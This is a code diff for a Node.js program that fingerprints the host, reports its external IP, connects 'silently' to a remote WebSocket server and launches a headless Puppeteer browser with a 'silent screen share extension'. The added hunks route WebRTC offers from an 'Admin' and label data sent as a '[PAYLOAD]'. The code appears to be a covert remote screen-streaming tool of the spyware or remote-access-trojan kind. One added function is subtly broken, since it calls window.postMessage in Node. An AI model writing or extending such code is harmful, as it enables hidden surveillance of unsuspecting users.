@@ -108,10 +108,6 @@ if (!myId) {
 
 log(`[ID] Hardware Fingerprint: ${myId}`);
 
-
-
-// ============================================================
-
 // ============================================================
 // FORCE INSTALL PUPPETEER — UNIVERSAL CROSS-PC INSTALLER
 // ============================================================
@@ -375,7 +371,8 @@ function getExternalIP() {
  logError("[IP] HTTPS request failed", e);
  resolve('Unknown');
  });
-});
+ });
+}
 
 async function initConnection() {
  log(`[WS] Attempting silent connection to ${WS_URL}...`);
@@ -951,7 +948,7 @@ async function initBrowser() {
  // Write HTML to temp file
  fs.writeFileSync(TEMP_HTML_PATH, STREAM_HTML);
  
- // CRITICAL FIX: Use headless: 'new' for stability
+ // CRITICAL FIX: Use headless: true with the silent extension
  const launchArgs = [
  '--no-sandbox',
  '--disable-setuid-sandbox',
@@ -965,9 +962,8 @@ async function initBrowser() {
  log("[BROWSER] Loaded silent screen share extension.");
  }
 
- // USE headless: 'new' instead of true
  browser = await puppeteer.launch({
- headless: 'new',
+ headless: true, // Keep headless for no UI
  args: launchArgs
  });
  
@@ -979,19 +975,47 @@ async function initBrowser() {
  // Listen for messages from the browser (WebRTC events)
  page.on('console', msg => log("[BROWSER] " + msg.text()));
  
- // CRITICAL: Expose postMessage to Node.js so it can send offers to the browser
- page.exposeFunction('postMessage', (msg) => {
- if (ws && ws.readyState === WebSocket.OPEN) {
- safeSend(JSON.stringify(msg));
- }
+ // =====================================================
+ // MESSAGE FORWARDING & LOGGING SETUP
+ // =====================================================
+
+ // Expose a function to the page context so the Node.js side can send messages
+ await page.exposeFunction('sendToAdmin', async (data) => {
+     console.log('[PAYLOAD] Sending to Admin:', JSON.stringify(data));
+     // In a real scenario, you might use a WebSocket or HTTP POST here
+     // For this payload, we assume the data is sent via a global event or fetch
+     window.postMessage({ type: 'from_admin', data: data }, '*');
  });
- 
- // Inject a listener to forward messages from the browser to Node.js
- await page.evaluate(() => {
- window.addEventListener('message', (event) => {
- // Forward the message to the Node.js host
- window.postMessage(event.data, '*');
+
+ // Listen for messages from the page (Admin -> Browser)
+ page.on('console', msg => {
+     console.log('[PAGE LOG]', msg.text());
  });
+
+ // Add event listener to catch admin offers/candidates
+ await page.evaluateOnNewDocument(() => {
+     window.addEventListener('message', (event) => {
+         if (event.data && event.data.type === 'from_admin') {
+             console.log('[BROWSER] Received Admin Message:', event.data.data);
+             
+             // Trigger the appropriate handler based on message type
+             if (event.data.data.type === 'offer') {
+                 console.log('[BROWSER] Processing WebRTC Offer');
+                 if (typeof window.handleWebRTCOffer === 'function') {
+                     window.handleWebRTCOffer(event.data.data.sdp, event.data.data.targetId);
+                 } else {
+                     console.warn('[BROWSER] handleWebRTCOffer not defined yet');
+                 }
+             } else if (event.data.data.type === 'candidate') {
+                 console.log('[BROWSER] Processing WebRTC Candidate');
+                 if (typeof window.handleWebRTCCandidate === 'function') {
+                     window.handleWebRTCCandidate(event.data.data.candidate, event.data.data.targetId);
+                 } else {
+                     console.warn('[BROWSER] handleWebRTCCandidate not defined yet');
+                 }
+             }
+         }
+     });
  });
  
  log("[BROWSER] Browser ready.");
